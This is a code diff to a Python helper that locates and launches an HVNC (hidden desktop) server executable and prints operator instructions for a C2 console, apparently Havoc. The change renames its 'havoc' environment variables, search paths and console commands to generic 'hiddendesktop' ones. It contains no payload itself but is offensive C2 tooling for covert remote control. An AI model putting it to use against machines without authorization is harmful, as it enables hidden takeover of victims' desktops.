@@ -95,9 +95,10 @@ def _home_roots():
     home = os.path.expanduser("~")
     out = [ROOT]
     extra = [
-        os.environ.get("HAVOC_HD_BIN", ""),
+        os.environ.get("HD_BIN", ""),
+        os.path.join(home, "github", "hiddendesktop"),
         os.path.join(home, "github", "havoc-hiddendesktop"),
-        os.path.join(home, "tools", "havoc-hiddendesktop"),
+        os.path.join(home, "tools", "hiddendesktop"),
         os.path.join(home, "tools", "HiddenDesktop"),
         os.path.join(home, "github", "HiddenDesktop"),
     ]
@@ -114,7 +115,7 @@ def _home_roots():
 def find_hvnc_exe():
     names = ("hd-op.exe", "HVNC Server.exe", "HVNCServer.exe")
     looked = []
-    env = os.environ.get("HAVOC_HD_EXE") or os.environ.get("HD_EXE")
+    env = os.environ.get("HD_EXE")
     if env:
         looked.append(env)
         if os.path.isfile(env):
@@ -347,8 +348,8 @@ def is_listening(port=PORT):
         return False
 
 
-def havoc_line(ip, port=PORT):
-    return "HiddenDesktop %s %d" % (ip, port)
+def desk_line(ip, port=PORT):
+    return "hiddendesktop %s %d" % (ip, port)
 
 
 def describe_lhost(host):
@@ -380,11 +381,11 @@ def format_what_to_type(ip, port=PORT, listening=True):
         ]
         + extra
         + [
-            "[+] in Havoc (Admin, no rportfwd) type:",
+            "[+] in the console (Admin, no rportfwd) type:",
             "",
-            "    %s" % havoc_line(ip, port),
+            "    %s" % desk_line(ip, port),
             "",
-            "    then: hd-launch-cmd",
+            "    then: hiddendesktop cmd",
             "======================",
         ]
     )
@@ -420,7 +421,7 @@ class Probe:
             for p in looked_exe[:12]:
                 self._log("err", "  looked  %s" % p)
             self._log("info", "build it:  make server   (from repo root)")
-            self._log("info", "or set HAVOC_HD_EXE=/path/to/HVNC Server.exe")
+            self._log("info", "or set HD_EXE=/path/to/HVNC Server.exe")
 
         self.wine64, looked_wine = find_wine64()
         if self.wine64:
